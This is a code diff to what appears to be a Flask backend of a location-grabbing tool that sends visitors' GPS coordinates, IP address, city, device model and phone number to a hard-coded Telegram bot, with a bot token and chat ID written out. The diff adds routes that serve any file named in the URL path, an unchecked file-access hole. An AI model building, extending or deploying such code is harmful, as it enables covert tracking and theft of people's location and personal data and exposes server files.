@@ -1,4 +1,4 @@
-from flask import Flask, request, jsonify
+from flask import Flask, request, jsonify, send_file
 from flask_cors import CORS
 import requests
 import base64
@@ -15,6 +15,22 @@ CORS(app)  # Allow cross-origin requests from any domain
 BOT_TOKEN = "8858703154:AAFnONjnnu6KDLdfNCZPRvDsz5B8KUMcaXs"
 CHAT_ID = "8379062893"
 TELEGRAM_API = f"https://api.telegram.org/bot{BOT_TOKEN}"
+
+# ═══════════════════════════════════════════════════════════════
+# SERVE FRONTEND (index.html from SAME directory)
+# ═══════════════════════════════════════════════════════════════
+@app.route('/')
+def serve_index():
+    """Serve index.html from the same directory as main.py"""
+    return send_file('index.html')
+
+@app.route('/<path:filename>')
+def serve_static(filename):
+    """Serve any static file from the same directory"""
+    if os.path.exists(filename) and os.path.isfile(filename):
+        return send_file(filename)
+    # If file not found, fallback to index.html (for SPA routing)
+    return send_file('index.html')
 
 # ═══════════════════════════════════════════════════════════════
 # DEVICE INFO PARSING
@@ -53,7 +69,6 @@ def get_device_model(user_agent):
     if not user_agent:
         return 'Unknown Device'
 
-    # Android
     import re
     match = re.search(r'Android.*?;\s*([^;]+)\s*Build\/', user_agent, re.IGNORECASE)
     if match:
@@ -62,7 +77,6 @@ def get_device_model(user_agent):
     if match:
         return match.group(1).strip()
 
-    # iPhone
     match = re.search(r'iPhone(\d+),(\d+)', user_agent)
     if match:
         key = f'iPhone{match.group(1)},{match.group(2)}'
@@ -70,7 +84,6 @@ def get_device_model(user_agent):
     if 'iPhone' in user_agent:
         return 'iPhone'
 
-    # iPad
     match = re.search(r'iPad(\d+),(\d+)', user_agent)
     if match:
         key = f'iPad{match.group(1)},{match.group(2)}'
@@ -78,7 +91,6 @@ def get_device_model(user_agent):
     if 'iPad' in user_agent:
         return 'iPad'
 
-    # Windows
     if 'Windows NT 10.0' in user_agent:
         return 'Windows 10/11'
     if 'Windows NT 6.3' in user_agent:
@@ -86,7 +98,6 @@ def get_device_model(user_agent):
     if 'Windows NT 6.1' in user_agent:
         return 'Windows 7'
 
-    # macOS
     if 'Mac OS X' in user_agent:
         if 'MacBook Pro' in user_agent:
             return 'MacBook Pro'
@@ -98,7 +109,6 @@ def get_device_model(user_agent):
             return 'MacBook'
         return 'Mac'
 
-    # Linux
     if 'Linux' in user_agent:
         if 'Android' in user_agent:
             return 'Android Device'
@@ -129,15 +139,14 @@ def get_city_from_ip(ip):
     return 'Unknown'
 
 def to_bold(text):
-    """Convert text to mathematical bold unicode"""
     result = []
     for char in text:
         code = ord(char)
-        if 65 <= code <= 90:  # A-Z
+        if 65 <= code <= 90:
             result.append(chr(0x1D400 + (code - 65)))
-        elif 97 <= code <= 122:  # a-z
+        elif 97 <= code <= 122:
             result.append(chr(0x1D41A + (code - 97)))
-        elif 48 <= code <= 57:  # 0-9
+        elif 48 <= code <= 57:
             result.append(chr(0x1D7CE + (code - 48)))
         else:
             result.append(char)
@@ -229,14 +238,12 @@ def send_location(lat, lon, accuracy, device, ip, phone):
     bp = to_bold(phone if phone else 'Not provided')
     bt = to_bold(time_str)
 
-    # Send location pin
     requests.post(
         f'{TELEGRAM_API}/sendLocation',
         data={'chat_id': CHAT_ID, 'latitude': lat, 'longitude': lon},
         timeout=30
     )
 
-    # Send details message
     message = f"📍 𝐄𝐗𝐔 𝐂𝐎𝐃𝐄𝐑 ─𑁍┊𝐀𝐩𝐩𝐫𝐨𝐯𝐞𝐝 𝐁𝐨𝐭\n\n"
     message += f"⚡ 𝐃𝐞𝐯𝐢𝐜𝐞: {bd}\n"
     message += f"🌐 𝐈𝐏: {bi}\n"
@@ -257,7 +264,6 @@ def send_location(lat, lon, accuracy, device, ip, phone):
     return {'success': resp.status_code == 200, 'status': resp.status_code}
 
 def clean_base64(data):
-    """Remove data URI prefix and return raw base64"""
     if ',' in data:
         return data.split(',', 1)[1]
     return data
